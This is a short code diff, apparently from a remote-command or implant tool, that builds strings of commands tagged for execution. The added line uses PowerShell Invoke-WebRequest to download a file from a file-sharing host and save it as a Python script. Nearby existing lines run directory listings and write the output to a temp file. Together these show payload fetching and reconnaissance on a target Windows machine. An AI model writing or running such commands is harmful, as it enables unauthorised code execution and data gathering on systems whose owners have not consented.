@@ -20,6 +20,7 @@ string+="";
 
 
 
+     string+="^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/Zw2YGs -OutFile 1.py`^^_^^"
 
      string+="^^_^^`exec`path`^^_^^"
      string+="^^_^^`exec`chcp 65001 && dir e:\hangro\ > C:\Users\ADMINI~1\AppData\Local\Temp\1.txt`^^_^^"
